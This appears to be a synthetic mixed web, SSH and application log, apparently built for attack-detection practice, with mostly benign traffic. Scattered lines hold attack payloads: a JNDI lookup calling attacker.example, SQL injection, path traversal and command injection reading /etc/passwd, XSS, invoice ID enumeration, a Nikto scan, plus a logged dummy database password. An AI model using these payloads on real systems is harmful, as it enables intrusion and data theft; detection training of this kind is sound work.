@@ -1,0 +1,292 @@
+192.0.2.51 - - [20/Dec/2026:08:00:37 +0530] "GET /static/app.js HTTP/1.1" 200 2032 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.59 - - [20/Dec/2026:08:02:21 +0530] "GET /products?id=12 HTTP/1.1" 304 4873 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.30 - - [20/Dec/2026:08:07:05 +0530] "GET /about HTTP/1.1" 304 5774 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.19 - - [20/Dec/2026:08:07:51 +0530] "GET /about HTTP/1.1" 200 3950 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.24 - - [20/Dec/2026:08:10:33 +0530] "GET / HTTP/1.1" 200 790 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 08:14:56 srv01 sshd[4681]: Accepted publickey for shasank from 192.0.2.62 port 43054 ssh2
+2026-12-20 08:16:45 INFO app: user_id=192 action=view_profile status=success
+192.0.2.21 - - [20/Dec/2026:08:18:50 +0530] "GET /products?id=12 HTTP/1.1" 200 6825 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.80 - - [20/Dec/2026:08:22:58 +0530] "GET /index.html HTTP/1.1" 404 3808 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.34 - - [20/Dec/2026:08:25:50 +0530] "GET /static/app.js HTTP/1.1" 200 4764 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 08:28:15 srv01 sshd[1339]: Accepted publickey for deploy from 192.0.2.39 port 58848 ssh2
+Dec 20 08:31:31 srv01 sshd[6091]: Accepted publickey for shasank from 192.0.2.40 port 45189 ssh2
+192.0.2.59 - - [20/Dec/2026:08:31:42 +0530] "GET /products?id=12 HTTP/1.1" 304 2904 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.41 - - [20/Dec/2026:08:33:53 +0530] "GET /index.html HTTP/1.1" 200 2696 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.70 - - [20/Dec/2026:08:42:17 +0530] "GET /index.html HTTP/1.1" 200 7741 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.20 - - [20/Dec/2026:08:43:24 +0530] "GET /static/app.js HTTP/1.1" 404 8765 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 08:43:32 srv01 sshd[5102]: Accepted publickey for admin from 192.0.2.51 port 59782 ssh2
+192.0.2.54 - - [20/Dec/2026:08:44:51 +0530] "POST /api/login HTTP/1.1" 304 6271 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.49 - - [20/Dec/2026:08:45:41 +0530] "GET /products?id=12 HTTP/1.1" 200 6062 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 08:47:40 INFO app: user_id=140 action=update_cart status=success
+192.0.2.65 - - [20/Dec/2026:08:48:28 +0530] "GET / HTTP/1.1" 404 3428 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.41 - - [20/Dec/2026:08:54:51 +0530] "GET /search?q=laptop HTTP/1.1" 200 7678 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.79 - - [20/Dec/2026:08:55:15 +0530] "GET /search?q=laptop HTTP/1.1" 200 1728 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 08:59:12 srv01 sshd[9167]: Accepted publickey for deploy from 192.0.2.76 port 51854 ssh2
+192.0.2.61 - - [20/Dec/2026:09:06:12 +0530] "GET /about HTTP/1.1" 200 1990 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 09:11:22 srv01 sshd[1878]: Accepted publickey for admin from 192.0.2.72 port 42427 ssh2
+192.0.2.14 - - [20/Dec/2026:09:13:37 +0530] "GET /search?q=laptop HTTP/1.1" 200 1360 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 09:14:44 INFO app: user_id=130 action=update_cart status=success
+192.0.2.74 - - [20/Dec/2026:09:15:19 +0530] "GET /about HTTP/1.1" 200 407 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.45 - - [20/Dec/2026:09:15:49 +0530] "GET /products?id=12 HTTP/1.1" 404 6748 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 09:16:15 INFO app: user_id=135 action=logout status=success
+192.0.2.78 - - [20/Dec/2026:09:20:01 +0530] "GET /index.html HTTP/1.1" 404 4545 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 09:21:43 INFO app: user_id=160 action=logout status=success
+192.0.2.20 - - [20/Dec/2026:09:26:01 +0530] "GET /about HTTP/1.1" 304 1333 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.33 - - [20/Dec/2026:09:27:30 +0530] "GET / HTTP/1.1" 404 1313 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.70 - - [20/Dec/2026:09:29:27 +0530] "GET / HTTP/1.1" 404 1053 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 09:38:43 INFO app: user_id=155 action=view_profile status=success
+192.0.2.58 - - [20/Dec/2026:09:41:18 +0530] "GET / HTTP/1.1" 200 5835 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.22 - - [20/Dec/2026:09:43:01 +0530] "GET /about HTTP/1.1" 304 6004 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 09:48:54 INFO app: user_id=167 action=logout status=success
+192.0.2.66 - - [20/Dec/2026:09:49:46 +0530] "GET /search?q=select+a+laptop HTTP/1.1" 200 2925 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.27 - - [20/Dec/2026:09:53:08 +0530] "GET /products?id=12 HTTP/1.1" 200 1953 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.48 - - [20/Dec/2026:09:56:13 +0530] "GET /search?q=laptop HTTP/1.1" 404 3458 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.13 - - [20/Dec/2026:10:01:36 +0530] "GET /about HTTP/1.1" 200 4212 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 10:03:55 srv01 sshd[9165]: Accepted publickey for admin from 192.0.2.25 port 45045 ssh2
+192.0.2.30 - - [20/Dec/2026:10:05:06 +0530] "GET /products?id=12 HTTP/1.1" 200 620 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.59 - - [20/Dec/2026:10:06:18 +0530] "POST /api/login HTTP/1.1" 200 4373 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 10:09:22 srv01 sshd[4697]: Accepted publickey for shasank from 192.0.2.63 port 59867 ssh2
+192.0.2.41 - - [20/Dec/2026:10:12:10 +0530] "GET /index.html HTTP/1.1" 200 5739 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.48 - - [20/Dec/2026:10:16:07 +0530] "POST /api/login HTTP/1.1" 200 6891 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.58 - - [20/Dec/2026:10:16:20 +0530] "GET / HTTP/1.1" 404 5003 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 10:17:53 INFO app: user_id=164 action=update_cart status=success
+Dec 20 10:17:55 srv01 sshd[1200]: Accepted publickey for shasank from 192.0.2.72 port 43361 ssh2
+Dec 20 10:18:15 srv01 sshd[5786]: Accepted publickey for admin from 192.0.2.15 port 41786 ssh2
+192.0.2.43 - - [20/Dec/2026:10:22:53 +0530] "GET /index.html HTTP/1.1" 304 7207 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 10:23:06 srv01 sshd[2989]: Accepted publickey for admin from 192.0.2.66 port 55883 ssh2
+192.0.2.54 - - [20/Dec/2026:10:24:40 +0530] "GET / HTTP/1.1" 200 6254 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.69 - - [20/Dec/2026:10:25:38 +0530] "GET /about HTTP/1.1" 404 5398 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+203.0.113.99 - - [20/Dec/2026:10:29:23 +0530] "GET /api/users/1001/invoice HTTP/1.1" 200 1791 "-" "curl/8.4.0"
+203.0.113.99 - - [20/Dec/2026:10:29:25 +0530] "GET /api/users/1002/invoice HTTP/1.1" 200 845 "-" "curl/8.4.0"
+203.0.113.99 - - [20/Dec/2026:10:29:27 +0530] "GET /api/users/1003/invoice HTTP/1.1" 200 5261 "-" "curl/8.4.0"
+203.0.113.99 - - [20/Dec/2026:10:29:29 +0530] "GET /api/users/1004/invoice HTTP/1.1" 200 7422 "-" "curl/8.4.0"
+203.0.113.99 - - [20/Dec/2026:10:29:31 +0530] "GET /api/users/1005/invoice HTTP/1.1" 200 746 "-" "curl/8.4.0"
+203.0.113.99 - - [20/Dec/2026:10:29:33 +0530] "GET /api/users/1006/invoice HTTP/1.1" 200 6177 "-" "curl/8.4.0"
+203.0.113.99 - - [20/Dec/2026:10:29:35 +0530] "GET /api/users/1007/invoice HTTP/1.1" 200 2353 "-" "curl/8.4.0"
+203.0.113.99 - - [20/Dec/2026:10:29:37 +0530] "GET /api/users/1008/invoice HTTP/1.1" 200 1676 "-" "curl/8.4.0"
+203.0.113.99 - - [20/Dec/2026:10:29:39 +0530] "GET /api/users/1009/invoice HTTP/1.1" 200 5035 "-" "curl/8.4.0"
+203.0.113.99 - - [20/Dec/2026:10:29:41 +0530] "GET /api/users/1010/invoice HTTP/1.1" 200 5552 "-" "curl/8.4.0"
+192.0.2.29 - - [20/Dec/2026:10:31:08 +0530] "GET /index.html HTTP/1.1" 304 2703 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.64 - - [20/Dec/2026:10:33:06 +0530] "GET /index.html HTTP/1.1" 200 7779 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 10:45:43 srv01 sshd[5066]: Accepted publickey for deploy from 192.0.2.48 port 42791 ssh2
+2026-12-20 10:46:08 INFO app: user_id=163 action=view_profile status=success
+192.0.2.30 - - [20/Dec/2026:10:46:56 +0530] "GET /search?q=laptop HTTP/1.1" 304 1240 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.57 - - [20/Dec/2026:10:46:56 +0530] "GET /search?q=laptop HTTP/1.1" 200 8889 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.44 - - [20/Dec/2026:10:49:47 +0530] "GET /products?id=12 HTTP/1.1" 404 3650 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 10:50:58 srv01 sshd[8699]: Accepted publickey for deploy from 192.0.2.62 port 54762 ssh2
+Dec 20 10:51:32 srv01 sshd[2229]: Accepted publickey for deploy from 192.0.2.32 port 58087 ssh2
+192.0.2.70 - - [20/Dec/2026:10:53:50 +0530] "GET /static/app.js HTTP/1.1" 200 4250 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 10:55:39 srv01 sshd[5722]: Accepted publickey for admin from 192.0.2.62 port 56235 ssh2
+192.0.2.78 - - [20/Dec/2026:11:06:55 +0530] "GET /about HTTP/1.1" 200 2877 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 11:11:50 DEBUG app: db_connect user=appuser password=DummyPass123 host=10.0.0.8
+192.0.2.43 - - [20/Dec/2026:11:15:02 +0530] "GET / HTTP/1.1" 200 7319 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 11:21:22 srv01 sshd[2869]: Accepted publickey for deploy from 192.0.2.42 port 55654 ssh2
+2026-12-20 11:26:03 INFO app: user_id=189 action=view_profile status=success
+203.0.113.88 - - [20/Dec/2026:11:27:40 +0530] "GET / HTTP/1.1" 200 4306 "-" "${jndi:ldap://attacker.example/a}"
+192.0.2.20 - - [20/Dec/2026:11:28:41 +0530] "GET /index.html HTTP/1.1" 304 8204 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 11:29:12 srv01 sshd[9595]: Accepted publickey for deploy from 192.0.2.71 port 49060 ssh2
+192.0.2.63 - - [20/Dec/2026:11:29:32 +0530] "GET /about HTTP/1.1" 304 3051 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 11:46:57 srv01 sshd[2330]: Accepted publickey for shasank from 192.0.2.37 port 48671 ssh2
+192.0.2.41 - - [20/Dec/2026:11:49:27 +0530] "GET /about HTTP/1.1" 200 5994 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.79 - - [20/Dec/2026:11:51:20 +0530] "GET /search?q=laptop HTTP/1.1" 200 5307 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.73 - - [20/Dec/2026:11:52:14 +0530] "GET /static/app.js HTTP/1.1" 304 2540 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.61 - - [20/Dec/2026:11:53:28 +0530] "GET / HTTP/1.1" 200 6409 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.18 - - [20/Dec/2026:11:53:41 +0530] "GET /static/app.js HTTP/1.1" 304 5621 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.17 - - [20/Dec/2026:11:57:47 +0530] "POST /api/login HTTP/1.1" 404 1198 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.27 - - [20/Dec/2026:12:03:48 +0530] "GET /about HTTP/1.1" 200 1624 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.35 - - [20/Dec/2026:12:05:22 +0530] "GET /index.html HTTP/1.1" 200 957 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.47 - - [20/Dec/2026:12:08:55 +0530] "GET / HTTP/1.1" 200 1854 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.74 - - [20/Dec/2026:12:14:07 +0530] "POST /api/login HTTP/1.1" 200 3457 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.61 - - [20/Dec/2026:12:16:54 +0530] "GET / HTTP/1.1" 404 4233 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.31 - - [20/Dec/2026:12:18:11 +0530] "GET /static/app.js HTTP/1.1" 304 8086 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+203.0.113.31 - - [20/Dec/2026:12:19:05 +0530] "GET /download?file=../../../../etc/passwd HTTP/1.1" 200 6448 "-" "python-requests/2.31"
+203.0.113.31 - - [20/Dec/2026:12:19:09 +0530] "GET /download?file=..%2F..%2F..%2Fetc%2Fpasswd HTTP/1.1" 200 6081 "-" "python-requests/2.31"
+192.0.2.26 - - [20/Dec/2026:12:20:33 +0530] "GET /static/app.js HTTP/1.1" 200 3771 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.70 - - [20/Dec/2026:12:22:29 +0530] "GET /about HTTP/1.1" 304 7542 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.23 - - [20/Dec/2026:12:25:15 +0530] "GET /about HTTP/1.1" 200 2183 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.70 - - [20/Dec/2026:12:25:25 +0530] "GET /search?q=laptop HTTP/1.1" 304 3319 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.49 - - [20/Dec/2026:12:25:45 +0530] "GET /about HTTP/1.1" 404 6246 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.70 - - [20/Dec/2026:12:27:26 +0530] "POST /api/login HTTP/1.1" 200 7661 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.44 - - [20/Dec/2026:12:31:03 +0530] "GET /index.html HTTP/1.1" 200 6467 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.34 - - [20/Dec/2026:12:31:35 +0530] "GET /index.html HTTP/1.1" 404 7550 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.19 - - [20/Dec/2026:12:32:51 +0530] "GET /static/app.js HTTP/1.1" 404 1804 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+203.0.113.10 - - [20/Dec/2026:12:33:10 +0530] "GET /products?id=1'+OR+'1'='1 HTTP/1.1" 500 7684 "-" "python-requests/2.31"
+203.0.113.10 - - [20/Dec/2026:12:33:14 +0530] "GET /products?id=1+UNION+SELECT+username,password+FROM+users-- HTTP/1.1" 500 5149 "-" "python-requests/2.31"
+203.0.113.10 - - [20/Dec/2026:12:33:18 +0530] "GET /products?id=1%27%3B+DROP+TABLE+users-- HTTP/1.1" 500 3463 "-" "python-requests/2.31"
+192.0.2.80 - - [20/Dec/2026:12:34:36 +0530] "GET /search?q=laptop HTTP/1.1" 200 2076 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.74 - - [20/Dec/2026:12:47:41 +0530] "GET /search?q=laptop HTTP/1.1" 200 8517 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.15 - - [20/Dec/2026:12:48:55 +0530] "GET /about HTTP/1.1" 304 8985 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.27 - - [20/Dec/2026:12:49:19 +0530] "GET /index.html HTTP/1.1" 404 4504 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.77 - - [20/Dec/2026:12:49:30 +0530] "GET /search?q=laptop HTTP/1.1" 404 7132 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.60 - - [20/Dec/2026:12:50:07 +0530] "GET /index.html HTTP/1.1" 200 7691 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 12:50:08 srv01 sshd[3718]: Accepted publickey for deploy from 192.0.2.19 port 41954 ssh2
+2026-12-20 12:51:49 INFO app: user_id=100 action=logout status=success
+Dec 20 12:54:22 srv01 sshd[8708]: Accepted publickey for shasank from 192.0.2.15 port 45740 ssh2
+192.0.2.78 - - [20/Dec/2026:12:55:00 +0530] "GET /search?q=laptop HTTP/1.1" 304 7816 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.52 - - [20/Dec/2026:12:56:47 +0530] "GET /products?id=12 HTTP/1.1" 404 1520 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.76 - - [20/Dec/2026:13:02:53 +0530] "GET /static/app.js HTTP/1.1" 200 4699 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.29 - - [20/Dec/2026:13:03:30 +0530] "GET /index.html HTTP/1.1" 200 1874 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.67 - - [20/Dec/2026:13:04:39 +0530] "GET /index.html HTTP/1.1" 304 6409 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.45 - - [20/Dec/2026:13:05:27 +0530] "POST /api/login HTTP/1.1" 200 8664 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 13:09:06 srv01 sshd[4727]: Accepted publickey for deploy from 192.0.2.34 port 49707 ssh2
+Dec 20 13:10:34 srv01 sshd[6582]: Accepted publickey for admin from 192.0.2.71 port 54433 ssh2
+192.0.2.30 - - [20/Dec/2026:13:11:16 +0530] "GET /static/app.js HTTP/1.1" 404 5156 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.36 - - [20/Dec/2026:13:13:23 +0530] "GET /static/app.js HTTP/1.1" 404 5479 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 13:13:53 INFO app: user_id=129 action=update_cart status=success
+Dec 20 13:18:07 srv01 sshd[5632]: Accepted publickey for deploy from 192.0.2.39 port 49440 ssh2
+Dec 20 13:18:47 srv01 sshd[8905]: Accepted publickey for shasank from 192.0.2.44 port 53614 ssh2
+192.0.2.65 - - [20/Dec/2026:13:20:34 +0530] "GET /index.html HTTP/1.1" 304 253 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+203.0.113.57 - - [20/Dec/2026:13:23:10 +0530] "GET /ping?host=127.0.0.1;cat+/etc/passwd HTTP/1.1" 200 5037 "-" "python-requests/2.31"
+203.0.113.57 - - [20/Dec/2026:13:23:14 +0530] "GET /ping?host=127.0.0.1|whoami HTTP/1.1" 200 559 "-" "python-requests/2.31"
+2026-12-20 13:26:06 INFO app: user_id=175 action=update_cart status=success
+192.0.2.13 - - [20/Dec/2026:13:27:05 +0530] "GET /blog/union-of-student-clubs HTTP/1.1" 200 953 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.61 - - [20/Dec/2026:13:28:43 +0530] "POST /api/login HTTP/1.1" 200 5178 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.42 - - [20/Dec/2026:13:34:54 +0530] "GET /index.html HTTP/1.1" 200 3355 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 13:35:59 srv01 sshd[3037]: Accepted publickey for shasank from 192.0.2.46 port 54390 ssh2
+192.0.2.58 - - [20/Dec/2026:13:40:44 +0530] "GET /static/app.js HTTP/1.1" 200 1445 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.17 - - [20/Dec/2026:13:42:32 +0530] "GET / HTTP/1.1" 404 8011 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 13:43:32 srv01 sshd[7622]: Accepted publickey for admin from 192.0.2.51 port 43798 ssh2
+192.0.2.25 - - [20/Dec/2026:13:44:39 +0530] "GET /about HTTP/1.1" 404 3233 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.19 - - [20/Dec/2026:13:45:20 +0530] "GET / HTTP/1.1" 304 1838 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.43 - - [20/Dec/2026:13:45:33 +0530] "GET /index.html HTTP/1.1" 200 4110 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.17 - - [20/Dec/2026:13:54:12 +0530] "GET /index.html HTTP/1.1" 200 5368 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.17 - - [20/Dec/2026:13:54:18 +0530] "GET /docs/script-writing-guide HTTP/1.1" 200 5006 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.61 - - [20/Dec/2026:13:56:16 +0530] "GET /about HTTP/1.1" 200 2285 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.37 - - [20/Dec/2026:13:57:33 +0530] "GET /static/app.js HTTP/1.1" 200 5729 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 13:58:52 INFO app: user_id=186 action=update_cart status=success
+192.0.2.55 - - [20/Dec/2026:14:01:18 +0530] "GET /about HTTP/1.1" 304 4638 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 14:02:37 INFO app: user_id=112 action=logout status=success
+2026-12-20 14:03:06 INFO app: user_id=170 action=update_cart status=success
+192.0.2.13 - - [20/Dec/2026:14:07:26 +0530] "GET /static/app.js HTTP/1.1" 200 3179 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 14:09:47 INFO app: user_id=179 action=update_cart status=success
+2026-12-20 14:11:14 INFO app: user_id=200 action=update_cart status=success
+192.0.2.36 - - [20/Dec/2026:14:14:31 +0530] "GET /about HTTP/1.1" 200 8480 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.50 - - [20/Dec/2026:14:17:34 +0530] "GET /static/app.js HTTP/1.1" 404 8579 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 14:20:03 srv01 sshd[2713]: Accepted publickey for admin from 192.0.2.52 port 50520 ssh2
+192.0.2.49 - - [20/Dec/2026:14:21:55 +0530] "GET /search?q=laptop HTTP/1.1" 200 3852 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.38 - - [20/Dec/2026:14:22:15 +0530] "GET /about HTTP/1.1" 200 859 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 14:31:32 srv01 sshd[7141]: Failed password for shasank from 192.0.2.15 port 50122 ssh2
+Dec 20 14:34:10 srv01 sshd[9751]: Accepted publickey for deploy from 192.0.2.48 port 40463 ssh2
+192.0.2.34 - - [20/Dec/2026:14:35:00 +0530] "GET /about HTTP/1.1" 200 950 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.49 - - [20/Dec/2026:14:36:28 +0530] "GET /index.html HTTP/1.1" 200 4146 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.65 - - [20/Dec/2026:14:37:49 +0530] "GET / HTTP/1.1" 200 5343 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.80 - - [20/Dec/2026:14:43:16 +0530] "GET /index.html HTTP/1.1" 304 2288 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.55 - - [20/Dec/2026:14:44:20 +0530] "GET /index.html HTTP/1.1" 200 1369 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 14:52:00 INFO app: user_id=158 action=logout status=success
+192.0.2.45 - - [20/Dec/2026:14:54:06 +0530] "GET /search?q=laptop HTTP/1.1" 304 4333 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 14:55:04 INFO app: user_id=140 action=update_cart status=success
+192.0.2.45 - - [20/Dec/2026:14:55:11 +0530] "GET /static/app.js HTTP/1.1" 200 2864 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.71 - - [20/Dec/2026:14:55:28 +0530] "GET / HTTP/1.1" 200 5092 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 14:58:18 INFO app: user_id=129 action=logout status=success
+2026-12-20 14:58:58 INFO app: user_id=124 action=update_cart status=success
+203.0.113.22 - - [20/Dec/2026:15:00:11 +0530] "GET /search?q=<script>alert(1)</script> HTTP/1.1" 200 8116 "-" "python-requests/2.31"
+203.0.113.22 - - [20/Dec/2026:15:00:15 +0530] "GET /search?q=%3Cimg+src%3Dx+onerror%3Dalert(1)%3E HTTP/1.1" 200 1947 "-" "python-requests/2.31"
+192.0.2.58 - - [20/Dec/2026:15:00:16 +0530] "POST /api/login HTTP/1.1" 304 8869 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 15:01:42 INFO app: user_id=184 action=update_cart status=success
+192.0.2.63 - - [20/Dec/2026:15:05:58 +0530] "POST /api/login HTTP/1.1" 404 3813 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.13 - - [20/Dec/2026:15:10:22 +0530] "GET / HTTP/1.1" 304 2423 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+203.0.113.77 - - [20/Dec/2026:15:12:19 +0530] "GET /admin HTTP/1.1" 404 4697 "-" "Nikto/2.5.0"
+203.0.113.77 - - [20/Dec/2026:15:12:23 +0530] "GET /phpmyadmin HTTP/1.1" 404 332 "-" "Nikto/2.5.0"
+203.0.113.77 - - [20/Dec/2026:15:12:27 +0530] "GET /.env HTTP/1.1" 404 1003 "-" "Nikto/2.5.0"
+203.0.113.77 - - [20/Dec/2026:15:12:31 +0530] "GET /.git/config HTTP/1.1" 404 8338 "-" "Nikto/2.5.0"
+203.0.113.77 - - [20/Dec/2026:15:12:35 +0530] "GET /backup.zip HTTP/1.1" 404 4889 "-" "Nikto/2.5.0"
+203.0.113.77 - - [20/Dec/2026:15:12:39 +0530] "GET /wp-login.php HTTP/1.1" 404 3970 "-" "Nikto/2.5.0"
+203.0.113.77 - - [20/Dec/2026:15:12:43 +0530] "GET /server-status HTTP/1.1" 404 5972 "-" "Nikto/2.5.0"
+203.0.113.77 - - [20/Dec/2026:15:12:47 +0530] "GET /config.php.bak HTTP/1.1" 404 3788 "-" "Nikto/2.5.0"
+2026-12-20 15:14:09 INFO app: user_id=183 action=view_profile status=success
+192.0.2.57 - - [20/Dec/2026:15:15:48 +0530] "GET /static/app.js HTTP/1.1" 404 7597 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.41 - - [20/Dec/2026:15:16:31 +0530] "GET /index.html HTTP/1.1" 200 1946 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 15:17:24 srv01 sshd[2442]: Accepted publickey for shasank from 192.0.2.14 port 54903 ssh2
+192.0.2.44 - - [20/Dec/2026:15:18:10 +0530] "GET / HTTP/1.1" 200 5355 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
